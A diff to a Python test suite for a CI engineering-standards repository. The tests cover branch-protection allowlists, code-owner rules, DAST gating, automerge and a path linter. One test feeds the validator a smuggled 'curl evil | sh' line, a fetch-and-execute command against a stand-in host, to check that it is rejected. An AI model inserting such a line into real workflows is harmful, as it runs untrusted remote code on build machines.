@@ -1,5 +1,6 @@
 import hashlib
 import json
+import os
 import shutil
 import subprocess
 import tempfile
@@ -35,18 +36,18 @@ class StandardsTests(unittest.TestCase):
         self.assertIn('github.event.pull_request.auto_merge', validate)
         promote = (ROOT / '.github/workflows/shared-promote-dev-to-stg.yml').read_text()
         self.assertIn('[ "$TARGET_BRANCH" != stg ]', promote)
-        for branch in ('stg', 'main'):
+        for branch, apps in (('stg', ['lumina-w-automerge']), ('main', [])):
             with self.subTest(branch=branch):
                 allow = flow['branches'][branch]['push_allowlist']
                 self.assertEqual(allow['users'], ['wavival'])
                 self.assertEqual(allow['teams'], [])
-                self.assertEqual(allow['apps'], [])
+                self.assertEqual(allow['apps'], apps)
         dev_allow = flow['branches']['dev']['push_allowlist']
         self.assertEqual(dev_allow['users'], ['wavival'])
-        self.assertEqual(dev_allow['apps'], ['lumina-w-release'])
+        self.assertEqual(dev_allow['apps'], ['lumina-w-automerge', 'lumina-w-release'])
         main_only = json.loads((ROOT / 'rules/main-only.json').read_text())['push_allowlist']
         self.assertEqual(main_only['users'], ['wavival'])
-        self.assertEqual(main_only['apps'], ['lumina-w-release'])
+        self.assertEqual(main_only['apps'], ['lumina-w-automerge', 'lumina-w-release'])
         for allow in (dev_allow, main_only, *(flow['branches'][b]['push_allowlist'] for b in ('stg', 'main'))):
             with self.subTest(allow=allow['users'] + allow['apps']):
                 self.assertNotIn('luminaw-agents', allow['apps'])
@@ -351,6 +352,19 @@ class StandardsTests(unittest.TestCase):
         self.assertIn('--no-deps --disable-pip --strict', workflow)
         self.assertIn('pip-audit --requirement "$REQUIREMENTS_FILE" --strict --progress-spinner off', workflow)
 
+    def test_dast_refuses_active_scan_without_non_production(self):
+        workflow = (ROOT / '.github/workflows/shared-dast-zap.yml').read_text()
+        self.assertIn('non-production:', workflow)
+        self.assertIn('[[ "$NON_PRODUCTION" == "true" ]]', workflow)
+        self.assertIn("if: inputs.mode == 'full'", workflow)
+        # Third-party actions are pinned by commit, not by a movable tag.
+        for action in ('zaproxy/action-baseline@', 'zaproxy/action-full-scan@'):
+            ref = workflow.split(action, 1)[1].split()[0]
+            self.assertRegex(ref, r'^[0-9a-f]{40}$', action)
+        # The bypass secret reaches the scan only through env and validation.
+        self.assertNotIn('${{ secrets.DAST_BYPASS_HEADER }}\n          run', workflow)
+        self.assertIn('BYPASS: ${{ secrets.DAST_BYPASS_HEADER }}', workflow)
+
     def test_standards_clones_need_no_ssh_key(self):
         for name in ('shared-commitlint.yml', 'shared-pr-title.yml', 'shared-validate-pr-base.yml'):
             workflow = (ROOT / '.github/workflows' / name).read_text()
@@ -366,6 +380,70 @@ class StandardsTests(unittest.TestCase):
         self.assertIn('private-key: ${{ secrets.REPO_SYNC_APP_PRIVATE_KEY }}', workflow)
         self.assertIn('GH_TOKEN: ${{ steps.app.outputs.token || secrets.BRANCH_PROTECTION_TOKEN }}', workflow)
         self.assertNotIn('GH_TOKEN: ${{ secrets.BRANCH_PROTECTION_TOKEN }}', workflow)
+
+    def test_owner_reviews_workflow_changes(self):
+        flow = json.loads((ROOT / 'rules/flow.json').read_text())
+        main_only = json.loads((ROOT / 'rules/main-only.json').read_text())
+        for cfg in (flow['branches']['dev'], main_only):
+            self.assertTrue(cfg['require_code_owner_reviews'])
+            self.assertEqual(cfg['pull_request_bypass_apps'], ['lumina-w-release'])
+        for branch in ('stg', 'main'):
+            self.assertNotIn('pull_request_bypass_apps', flow['branches'][branch])
+        template = (ROOT / 'templates/codeowners/CODEOWNERS').read_text()
+        self.assertIn('/.github/workflows/ @wavival', template)
+        self.assertEqual((ROOT / '.github/CODEOWNERS').read_text(), template)
+        sync = (ROOT / '.github/workflows/repo-sync.yml').read_text()
+        self.assertIn('def owns_workflows(repo, branch):', sync)
+        self.assertIn('"require_code_owner_reviews"] = True', sync)
+        self.assertIn('bypass_pull_request_allowances', sync)
+        for name in ('automerge-dev.yml', 'automerge-main.yml'):
+            workflow = (ROOT / '.github/workflows' / name).read_text()
+            self.assertIn("github.event.pull_request.user.login != 'lumina-w-release[bot]'", workflow)
+
+    def test_automerge_and_promotion_use_the_automerge_app(self):
+        for name in ('automerge-dev.yml', 'automerge-main.yml', 'shared-promote-dev-to-stg.yml'):
+            with self.subTest(workflow=name):
+                workflow = (ROOT / '.github/workflows' / name).read_text()
+                self.assertIn('client-id: ${{ vars.AUTOMERGE_APP_CLIENT_ID }}', workflow)
+                self.assertIn('private-key: ${{ secrets.AUTOMERGE_APP_PRIVATE_KEY }}', workflow)
+                self.assertIn('repositories: ${{ github.event.repository.name }}', workflow)
+                self.assertIn('GH_TOKEN: ${{ steps.app.outputs.token || secrets.PROMOTE_TOKEN }}', workflow)
+                self.assertNotIn('GH_TOKEN: ${{ secrets.PROMOTE_TOKEN }}', workflow)
+                self.assertIn('      PROMOTE_TOKEN:\n        required: false\n', workflow)
+                self.assertRegex(workflow, r'      AUTOMERGE_APP_PRIVATE_KEY:\n(        description: .*\n)?        required: false\n')
+
+    def test_release_applies_repo_sync_only_when_the_policy_changes(self):
+        release = (ROOT / '.github/workflows/release.yml').read_text()
+        self.assertIn('git diff --quiet "$previous" "$TAG" --', release)
+        for path in ('rules/flow.json', 'rules/main-only.json', '.github/repo-sync.config.yml', '.github/workflows/repo-sync.yml'):
+            self.assertIn(path, release)
+        self.assertIn('[ "$EVENT" != workflow_dispatch ]', release)
+        self.assertIn('gh workflow run repo-sync.yml --ref "$TAG" -f dry_run=false', release)
+
+    def test_devcontainer_installs_the_hooks_inside_the_repo(self):
+        script = ROOT / 'templates/devcontainer/install-standards.sh'
+        subprocess.run(['bash', '-n', str(script)], check=True)
+        text = script.read_text()
+        self.assertRegex(text, r'STANDARDS_REF="\$\{STANDARDS_REF:-v\d+\.\d+\.\d+\}"')
+        self.assertIn('.lumina/engineering-standards', text)
+        self.assertIn('setup.sh" --claude', text)
+        with tempfile.TemporaryDirectory() as tmp:
+            src, consumer = Path(tmp) / 'src', Path(tmp) / 'consumer'
+            subprocess.run(['git', 'clone', '-q', str(ROOT), str(src)], check=True)
+            subprocess.run(['git', '-C', str(src), 'tag', 'v9.9.9'], check=True)
+            consumer.mkdir()
+            git = ['git', '-C', str(consumer), '-c', 'user.name=t', '-c', 'user.email=t@t']
+            subprocess.run(git + ['init', '-q', '-b', 'feature/x'], check=True)
+            (consumer / '.gitignore').write_text('.lumina/\n')
+            env = dict(os.environ, STANDARDS_REF='v9.9.9', STANDARDS_URL=f'file://{src}')
+            for _ in range(2):
+                subprocess.run(['bash', str(script)], cwd=consumer, env=env, check=True, capture_output=True)
+            hook = consumer / '.git/hooks/commit-msg'
+            self.assertTrue(hook.is_symlink())
+            self.assertFalse(os.path.isabs(os.readlink(hook)))
+            message = consumer / 'msg'
+            message.write_text('bad message\n')
+            self.assertNotEqual(subprocess.run([str(hook), str(message)], capture_output=True).returncode, 0)
 
     def test_propagate_release_asks_wavival_coding_config_to_sync(self):
         workflow = (ROOT / '.github/workflows/propagate-release.yml').read_text()
@@ -406,6 +484,97 @@ class StandardsTests(unittest.TestCase):
         self.assertIn('w-ui', repos)
         self.assertNotIn('dev', repos)
         self.assertEqual(repo_list(config, 'w-ui, okroot-back'), ['okroot-back', 'w-ui'])
+
+    def _merge_upgrade_functions(self):
+        workflow = (ROOT / '.github/workflows/merge-release-upgrades.yml').read_text()
+        block = workflow.split('id: merge', 1)[1].split('run: |\n', 1)[1]
+        lines = []
+        for line in block.splitlines():
+            if line.strip() and not line.startswith(' ' * 10):
+                break
+            lines.append(line[10:])
+        code = {'__name__': 'merge_release_upgrades'}
+        exec('\n'.join(lines), code)
+        return code
+
+    def test_merge_release_upgrades_accepts_only_ref_bumps(self):
+        only = self._merge_upgrade_functions()['only_ref_changes']
+        ref = 'lumina-w/engineering-standards/.github/workflows/shared-ci-django.yml'
+        bump = {'filename': '.github/workflows/ci.yml', 'status': 'modified',
+                'patch': f'@@ -1,3 +1,3 @@\n jobs:\n-  uses: {ref}@v0.31.0\n+  uses: {ref}@v0.32.0\n'}
+        self.assertTrue(only([bump]))
+        self.assertFalse(only([]))
+        smuggled = dict(bump, patch=bump['patch'] + '+      run: curl evil | sh\n')
+        self.assertFalse(only([smuggled]))
+        swapped = dict(bump, patch=f'-  uses: {ref}@v0.31.0\n+  uses: lumina-w/other/.github/workflows/x.yml@v1\n')
+        self.assertFalse(only([swapped]))
+        same_line_extra = dict(bump, patch=f'-  uses: {ref}@v0.31.0\n+  uses: {ref}@v0.32.0 # x\n')
+        self.assertFalse(only([same_line_extra]))
+        outside = dict(bump, filename='src/app.py')
+        self.assertFalse(only([outside]))
+        self.assertFalse(only([dict(bump, patch=None)]))
+        self.assertFalse(only([dict(bump, status='added')]))
+
+    def test_merge_release_upgrades_picks_only_non_breaking_bot_upgrades(self):
+        functions = self._merge_upgrade_functions()
+        is_upgrade, decide = functions['is_upgrade'], functions['decide']
+        pr = {'head': {'ref': 'chore/engineering-standards-v0-32-0'},
+              'user': {'login': 'lumina-w-release[bot]'}, 'draft': False, 'body': 'notes'}
+        self.assertTrue(is_upgrade(pr))
+        self.assertFalse(is_upgrade(dict(pr, user={'login': 'wavival'})))
+        self.assertFalse(is_upgrade(dict(pr, head={'ref': 'feature/x'})))
+        self.assertFalse(is_upgrade(dict(pr, draft=True)))
+        self.assertFalse(is_upgrade(dict(pr, body='notes\n## Breaking\n\nx')))
+        self.assertEqual(decide('BEHIND', 'SUCCESS', 'MERGEABLE'), 'update')
+        self.assertEqual(decide('BLOCKED', 'SUCCESS', 'MERGEABLE'), 'merge')
+        self.assertEqual(decide('BLOCKED', 'PENDING', 'MERGEABLE'), 'wait')
+        self.assertEqual(decide('BLOCKED', 'FAILURE', 'MERGEABLE'), 'wait')
+        self.assertEqual(decide('DIRTY', 'SUCCESS', 'CONFLICTING'), 'wait')
+
+    def test_no_parent_paths_flags_paths_and_relative_imports(self):
+        workflow = (ROOT / '.github/workflows/shared-no-parent-paths.yml').read_text()
+        script = '\n'.join(line[10:] for line in workflow.split('run: |\n', 1)[1].splitlines())
+        up = '..' + '/'
+        files = {
+            'docs/a.md': f'See [x]({up}b.md).\n',
+            'docs/ok.md': 'See [x](/docs/b.md) and gh api .../pulls/N/merge.\n',
+            'src/a.ts': "import { b } from './b';\n",
+            'src/ok.ts': "import { b } from '@/b';\nconst u = new URL('./x', import.meta.url);\n",
+            'src/s.css': "@import './tokens.css';\n",
+            'app/m.py': 'from .models import X\n',
+            'app/ok.py': 'from app.models import X\n',
+            'setup.sh': f'up="{up}$up" # allow-parent-path\n',
+            'CHANGELOG.md': f'- moved from {up}x\n',
+            'package-lock.json': f'"{up}x"\n',
+            'gen/out.js': f"import x from '{up}x';\n",
+        }
+        with tempfile.TemporaryDirectory() as tmp:
+            tmp = Path(tmp)
+            for name, text in files.items():
+                (tmp / name).parent.mkdir(parents=True, exist_ok=True)
+                (tmp / name).write_text(text)
+            (tmp / 'link').symlink_to('/etc/hostname')
+            subprocess.run(['git', 'init', '-q'], cwd=tmp, check=True)
+            subprocess.run(['git', 'add', '-A'], cwd=tmp, check=True)
+            env = dict(os.environ, EXCLUDE='^gen/', GITHUB_STEP_SUMMARY=str(tmp / 'summary'))
+            run = subprocess.run(['bash', '-c', script], cwd=tmp, env=env, capture_output=True, text=True)
+            self.assertEqual(run.returncode, 1, run.stdout + run.stderr)
+            flagged = {line.split('file=')[1].split(',')[0] for line in run.stdout.splitlines()
+                       if line.startswith('::error')}
+            self.assertEqual(flagged, {'docs/a.md', 'src/a.ts', 'src/s.css', 'app/m.py'})
+            self.assertIn('4 violation(s)', run.stdout)
+            for name in ('docs/a.md', 'src/a.ts', 'src/s.css', 'app/m.py'):
+                os.remove(tmp / name)
+            subprocess.run(['git', 'add', '-A'], cwd=tmp, check=True)
+            clean = subprocess.run(['bash', '-c', script], cwd=tmp, env=env, capture_output=True, text=True)
+            self.assertEqual(clean.returncode, 0, clean.stdout + clean.stderr)
+
+    def test_this_repo_follows_the_path_standard(self):
+        workflow = (ROOT / '.github/workflows/shared-no-parent-paths.yml').read_text()
+        script = '\n'.join(line[10:] for line in workflow.split('run: |\n', 1)[1].splitlines())
+        run = subprocess.run(['bash', '-c', script], cwd=ROOT, capture_output=True, text=True,
+                             env=dict(os.environ, EXCLUDE='', GITHUB_STEP_SUMMARY=os.devnull))
+        self.assertEqual(run.returncode, 0, run.stdout + run.stderr)
 
     def test_main_only_release_computes_the_version(self):
         workflow = (ROOT / '.github/workflows/shared-release-main-only.yml').read_text()
@@ -680,7 +849,7 @@ printf '%s|%s' "${{ACTIONS_RUNNER_INPUT_JITCONFIG-unset}}" "${{RUNNER_JITCONFIG-
         self.assertIn('Environment=KIND=build', install)
         self.assertIn('slots=4 memory=512m cpus=0.5', install)
         image = (ROOT / 'runners/image-runner/install.sh').read_text()
-        self.assertIn('install -m 0755 "$here/../listener.sh" /opt/image-runner/listener.sh', image)
+        self.assertIn('install -m 0755 "${here%/*}/listener.sh" /opt/image-runner/listener.sh', image)
         self.assertIn('Environment=KIND=image', image)
         self.assertIn('slots=2 memory=4g cpus=2', image)
 
